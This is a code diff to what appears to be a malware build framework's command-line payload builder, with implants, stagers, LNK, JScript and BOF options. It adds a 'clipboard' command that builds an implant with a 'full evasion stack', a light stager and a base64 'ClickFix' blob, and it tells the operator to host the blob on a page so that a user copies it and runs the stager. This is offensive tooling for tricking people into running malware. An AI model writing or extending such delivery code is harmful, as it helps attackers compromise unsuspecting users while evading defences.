@@ -63,7 +63,7 @@ class BuildMixin:
     # ── build ─────────────────────────────────────────────────────────────────
 
     def do_build(self, arg):
-        """build [show|config|local|implant|stager|jscript|lnk|zip|station|thornldr|thornbof|encrypt|bof|deliver]  —  Payload builder"""
+        """build [show|config|local|implant|stager|jscript|lnk|zip|clipboard|station|thornldr|thornbof|encrypt|bof|deliver]  —  Payload builder"""
         parts = arg.strip().split()
         sub   = parts[0].lower() if parts else ""
 
@@ -77,6 +77,7 @@ class BuildMixin:
             "jscript":  self._do_build_jscript,
             "lnk":      self._do_build_lnk,
             "zip":      self._do_build_zip,
+            "clipboard": self._do_build_clipboard,
             "station":  lambda: self._do_build_station(parts[1] if len(parts) > 1 else ""),
             "deliver":  self._do_build_deliver,
             "encrypt":   lambda: self._do_build_encrypt(parts[1:]),
@@ -269,6 +270,40 @@ class BuildMixin:
     def _do_build_jscript(self):
         jscript_stager(self._build_cfg())
 
+    def _do_build_clipboard(self):
+        """build clipboard  —  Build implant + light clipboard stager + base64 ClickFix blob (local)."""
+        if not self._build_guard(require_cargo=True): return
+        cfg = self._build_cfg()
+
+        print()
+        profile_cfg = select_profile()
+        if profile_cfg is not None:
+            cfg.update(profile_cfg)
+        else:
+            cfg.update(select_implant_components())
+
+        # Force the light clipboard stager and request the base64 blob.
+        cfg["component_stager"] = "clipboard_stager"
+        cfg["clipboard_blob"]   = True
+        save_build_cfg(cfg)
+
+        info(f"Stager: {cyan('clipboard_stager')}  (light, no network fetch)")
+        info(f"Implant: full evasion stack from profile/selection above")
+        print()
+
+        if not build_all(cfg):
+            err("clipboard build failed")
+            return
+
+        impl_name = cfg.get("implant_filename", "").strip()
+        blob_name = (impl_name or "beacon") + ".b64"
+        stager_name = cfg.get("stager_filename", "stager_release.exe")
+        print()
+        ok("Clipboard delivery ready:")
+        info(f"  stager:       backdoors/stagers/{stager_name}")
+        info(f"  base64 blob:  backdoors/implant/{blob_name}")
+        info(f"  host the .b64 text on your ClickFix page; user copies it, runs the stager.")
+
     def _do_build_lnk(self):
         do_lnk(self._build_cfg())
 
@@ -313,7 +348,7 @@ class BuildMixin:
         encrypt_shellcode_file(input_path, output_path, self._build_cfg())
 
     def complete_build(self, text, line, begidx, endidx):
-        subs = ["show", "config", "local ", "implant ", "stager ", "jscript", "lnk", "zip", "station", "thornldr", "thornbof", "encrypt", "bof ", "deliver"]
+        subs = ["show", "config", "local ", "implant ", "stager ", "jscript", "lnk", "zip", "clipboard", "station", "thornldr", "thornbof", "encrypt", "bof ", "deliver"]
         if "local " in line:
             return [o for o in ("on", "off", "status", "toggle") if o.startswith(text)]
         if "encrypt" in line or "bof " in line:
